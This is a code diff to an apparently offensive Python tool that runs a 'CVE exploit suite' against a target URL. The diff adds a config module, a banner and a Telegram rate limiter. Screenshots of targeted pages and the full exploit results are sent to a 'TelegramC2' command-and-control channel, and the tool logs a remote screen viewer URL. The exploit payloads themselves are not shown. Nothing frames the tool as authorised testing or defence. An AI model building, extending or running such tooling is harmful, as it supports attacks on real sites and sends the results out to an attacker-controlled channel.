@@ -46,6 +46,19 @@ try:
 except ImportError:
     sync_playwright = None
 
+# [NEW] companion modules — optional at import time so cve_module still runs
+# standalone if you only copied cve_module.py.
+try:
+    from config import CONFIG, print_banner
+except ImportError:
+    CONFIG = None
+    print_banner = None
+
+try:
+    from telegram_ratelimit import TelegramRateLimiter
+except ImportError:
+    TelegramRateLimiter = None
+
 logging.basicConfig(
     level=logging.INFO,
     format='%(asctime)s [%(name)s] %(message)s',
@@ -934,6 +947,13 @@ def main():
 
     args = parser.parse_args()
 
+    # [NEW] Cyberpunk banner + config validation (optional companion module)
+    if print_banner:
+        print_banner()
+    if CONFIG:
+        for w in CONFIG.validate():
+            log.warning("config: %s", w)
+
     engine = CVEExploiter(args.url, timeout=args.timeout)
     result = engine.run_cve_exploit_suite()
 
@@ -979,8 +999,18 @@ def main():
                     urls.append(u if u.startswith('http') else urljoin(args.url, u))
             ec = EvidenceCapture()
             try:
+                # [NEW] route screenshot sends through the rate limiter when
+                # available; otherwise use TelegramC2 directly.
+                tg_lim = None
                 if args.screenshot_send and args.telegram:
-                    cap = ec.capture_and_send(urls, TelegramC2(),
+                    if TelegramRateLimiter and CONFIG:
+                        tg_lim = TelegramRateLimiter(
+                            CONFIG.telegram,
+                            state_file=".webcve_telegram_state.json")
+                    else:
+                        tg_lim = TelegramC2()
+                if args.screenshot_send and args.telegram:
+                    cap = ec.capture_and_send(urls, tg_lim,
                                               caption_prefix='WebCVE evidence')
                 else:
                     shots = ec.capture(urls, pdf=args.screenshot_pdf)
@@ -1019,7 +1049,14 @@ def main():
                     log.info("Remote screen viewer: %s", res['viewer_url'])
 
     if args.telegram:
-        TelegramC2().send_message(json.dumps(result, indent=2)[:4000])
+        # [NEW] route the final report through the rate limiter when available.
+        if TelegramRateLimiter and CONFIG:
+            tg = TelegramC2()
+            tg_lim = TelegramRateLimiter(CONFIG.telegram,
+                                         state_file=".webcve_telegram_state.json")
+            tg_lim.send_message(tg, json.dumps(result, indent=2)[:4000])
+        else:
+            TelegramC2().send_message(json.dumps(result, indent=2)[:4000])
 
     print(json.dumps(result, indent=2))
 
